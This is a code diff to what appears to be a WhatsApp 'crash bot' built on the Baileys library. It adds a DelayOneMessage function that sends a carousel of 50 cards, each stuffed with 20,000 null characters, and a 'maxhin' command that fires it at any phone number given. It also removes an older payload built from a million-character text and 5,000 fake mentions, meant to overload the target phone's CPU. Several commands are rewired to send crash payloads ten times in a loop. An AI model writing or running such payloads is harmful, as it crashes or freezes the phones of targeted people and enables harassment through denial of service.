@@ -238,54 +238,109 @@ async function VsxBlankNewlaster(rich, target) {
 
   await rich.relayMessage(target, message.message, { messageId: message.key.id })
       }
-  
-  async function VsxForceCloseiOS(rich, target) {
+
+  async function DelayOneMessage(target, rich) {
   try {
-    // On multiplie le texte par 33 par rapport à ton ancien (30 000 -> 1 000 000)
-    // Ça fait un payload d'environ 2 Mo de texte, ce qui passe la validation de WhatsApp.
-    const massiveText = "ꦾ" + "ꦽ".repeat(1000000); 
-    
-    // Un buffer minuscule juste pour valider le format image (pas de crash Render)
-    const tinyBuffer = Buffer.alloc(10);
+    // 1. Récupération de l'image
+    const imageBuffer = (await axios.get("https://files.catbox.moe/kqz0v9.jpg", {
+      responseType: "arraybuffer"
+    })).data;
 
-    // On génère 5000 fausses mentions pour surcharger le CPU du téléphone cible
-    const fakeJids = Array(5000).fill("0@s.whatsapp.net");
+    // 2. Préparation de l'image via rich.waUploadToServer
+    const media = await prepareWAMessageMedia(
+      { image: imageBuffer },
+      { upload: rich.waUploadToServer }
+    );
 
-    const message = generateWAMessageFromContent(target, proto.Message.fromObject({
-      newsletterAdminInviteMessage: {
-        newsletterJid: "1234567890@newsletter",
-        newsletterName: massiveText, // On met le gros texte ici
-        jpegThumbnail: tinyBuffer,
-        caption: massiveText,        // Et ici
-        inviteExpiration: Math.floor(Date.now() / 1000) + (7 * 24 * 60 * 60),
-        inviteMessage: "Hi bro it's me from natsu"
-      },
+    const header = {
+      imageMessage: media.imageMessage,
+      hasMediaAttachment: false,
       contextInfo: {
-        mentionedJid: fakeJids, // La surcharge CPU est ici
-        forwardingScore: 999,
+        forwardingScore: 666,
         isForwarded: true,
-        businessMessageForwardInfo: {
-          businessOwnerJid: "242068586731@s.whatsapp.net"
-        },
-        externalAdReply: {
-          title: massiveText,        // Et ici
-          body: massiveText,         // Et ici
-          thumbnail: tinyBuffer,
-          mediaType: 1,
-          renderLargerThumbnail: true,
-          showAdAttribution: true,
+        stanzaId: "./rikz.pdf-" + Date.now(),
+        participant: "0@s.whatsapp.net",
+        remoteJid: "status@broadcast",
+        quotedMessage: {
+          extendedTextMessage: {
+            text: "cuma bisa melihat dia sama yang laen🤧",
+            contextInfo: {
+              mentionedJid: ["13135550002@s.whatsapp.net"],
+              externalAdReply: {
+                title: "RikzzZhiro",
+                body: "./Rikzz.pdf",
+                thumbnailUrl: "",
+                mediaType: 1,
+                sourceUrl: "https://RikzzZhiro.my.id",
+                showAdAttribution: false
+              }
+            }
+          }
         }
       }
-    }), { userJid: rich.user.id })
+    };
 
-    await rich.relayMessage(target, message.message, { messageId: message.key.id })
-    return true
-  } catch (e) {
-    console.log('VsxBlankNewlaster massif refusé -', e?.message || e)
-    return { ok: false, error: String(e?.message || e) }
+    const cards = [];
+    for (let r = 0; r < 50; r++) {
+      cards.push({
+        header,
+        nativeFlowMessage: {
+          name: "cta_copy",
+          messageParamsJson: "\u0000".repeat(20000) // La charge null (crash)
+        }
+      });
+    }
+
+    const msg = generateWAMessageFromContent(
+      target,
+      {
+        viewOnceMessage: {
+          message: {
+            interactiveMessage: {
+              body: { text: " X-FLOW CRASHED " },
+              carouselMessage: {
+                cards,
+                messageVersion: 1
+              },
+              contextInfo: {
+                businessMessageForwardInfo: {
+                  businessOwnerJid: "13135550002@s.whatsapp.net"
+                },
+                stanzaId: "RikzzZhiro" + "-Id" + Math.floor(Math.random() * 99999),
+                forwardingScore: 100,
+                isForwarded: true,
+                mentionedJid: ["13135550002@s.whatsapp.net"],
+                externalAdReply: {
+                  title: "ayah mau iphone",
+                  body: "RikzzZhiro",
+                  thumbnailUrl: "https://RikzzZhiro.com/",
+                  mediaType: 1,
+                  mediaUrl: "",
+                  sourceUrl: null,
+                  showAdAttribution: false
+                }
+              }
+            }
+          }
+        }
+      },
+      {}
+    );
+
+    // ICI : on utilise rich au lieu de sock
+    await rich.relayMessage(target, msg.message, {
+      participant: { jid: target },
+      messageId: msg.key.id
+    });
+    
+    console.log("✅ Sukses Send Delay Icibos🚯");
+    return true;
+  } catch (err) {
+    console.error("❌ DelayOneMessage Error:", err);
+    return { ok: false, error: String(err) };
   }
-}
-
+  }
+  
 //============
 async function sendImage(imageUrl, caption) {
   rich.sendMessage(m.chat, {
@@ -761,7 +816,7 @@ case "forceclose": {
 
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxTrueForceClose(rich, target)
+    const envoi = await VsxBlankNewlaster(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
@@ -788,7 +843,7 @@ case "delayghost": {
 
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxLocationCrashAndroid(rich, target)
+    const envoi = await VsxBlankNewlaster(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
@@ -846,7 +901,7 @@ case "ios-killer": {
 
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxPollCrashiOS(rich, target)
+    const envoi = await VsxBlankNewlaster(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
@@ -873,7 +928,7 @@ case "ios-crash": {
 
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxInvisibleHeavyiOS(rich, target)
+    const envoi = await VsxBlankNewlaster(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
@@ -900,7 +955,7 @@ case "appleios": {
 
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxForceCloseiOS(rich, target)
+    const envoi = await VsxBlankNewlaster(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
@@ -928,7 +983,7 @@ case "blank-ish": {
 
   let fails = 0
   for (let i = 0; i < 10; i++) {
-    const envoi = await VsxNuclearPayload(rich, target)
+    const envoi = await VsxBlankNewlaster(rich, target)
     if (envoi && envoi.ok === false) {
       fails++
       console.log(`bug ${command}: payload ${i + 1}/10 refusé -`, envoi.error)
@@ -941,6 +996,28 @@ case "blank-ish": {
   await doneress()
 }
 break
+
+case "maxhin":
+{
+  if (!text) return reply(`* Wrong Format ❌*\nExample : ${command} 242xxx`)
+  const target = (args[0] || "").replace(/[^0-9]/g, "") + '@s.whatsapp.net'
+
+  await reply(`╭─────────────────❍
+│  _P҇r҇o҇c҇e҇s҇s҇ B҇u҇g҇ A҇c҇t҇i҇v҇e҇d҇🩸..._
+╰─────────────────❍
+
+  ⃟𝗗𝗲𝗻𝘁𝘀𝘂𝗖𝗿𝗮𝘀𝗵𝗲𝗿⃝♞ 🍷`)
+
+  // On l'appelle juste une ou deux fois max
+  const envoi = await DelayOneMessage(target, rich)
+  
+  if (envoi && envoi.ok === false) {
+    await reply(`⚠️ Send to ${target} failed.\nReason : ${envoi.error}`)
+  }
+
+  await doneress()
+}
+break;
 
 // ═══════════════════════════════════════════════════════════
 //  BUG GÉNÉRIQUE  —  .machin
